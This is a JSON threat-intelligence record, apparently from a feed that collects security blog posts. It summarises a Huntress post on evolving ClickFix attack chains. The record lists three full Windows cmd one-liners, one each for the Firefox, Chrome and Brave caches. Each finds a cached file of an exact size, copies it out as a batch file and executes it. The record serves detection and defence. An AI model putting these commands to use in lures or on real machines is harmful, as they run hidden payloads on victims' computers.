@@ -1,0 +1,35 @@
+{
+ "id": "2026-11-10-huntress-beyond-the-clipboard-the-evolving-tradecraft-of-clickfix",
+ "source": "huntress",
+ "sourceName": "Huntress",
+ "title": "Beyond the clipboard: The evolving tradecraft of ClickFix",
+ "url": "https://www.huntress.com/blog/the-evolving-tradecraft-of-clickfix",
+ "published": "2026-11-10",
+ "summary": "ClickFix techniques are evolving. Huntress breaks down four attack chains: lateral movement, hidden PNG payloads, Node.js RATs and cache seeing.",
+ "techniques": [],
+ "cves": [],
+ "queries": [],
+ "artifacts": [
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd /c for /r \"%LOCALAPPDATA%\\Mozilla\\Firefox\\Profiles\" %f in (f_*) do @if %~zif==17635 copy \"%f\" %TEMP%\\t.bat >nul 2>nul&%TEMP%\\t.bat",
+   "program": "cmd.exe",
+   "section": "Cache me if you can"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd /c for /r \"%LOCALAPPDATA%\\Google\\Chrome\\User Data\" %f in (f_*) do @if %~zif==17635 copy \"%f\" %TEMP%\\t.bat >nul 2>nul&%TEMP%\\t.bat",
+   "program": "cmd.exe",
+   "section": "Cache me if you can"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd /c for /r \"%LOCALAPPDATA%\\BraveSoftware\\Brave-Browser\\User Data\" %f in (f_*) do @if %~zif==17635 copy \"%f\" %TEMP%\\t.bat >nul 2>nul&%TEMP%\\t.bat",
+   "program": "cmd.exe",
+   "section": "Cache me if you can"
+  }
+ ]
+}
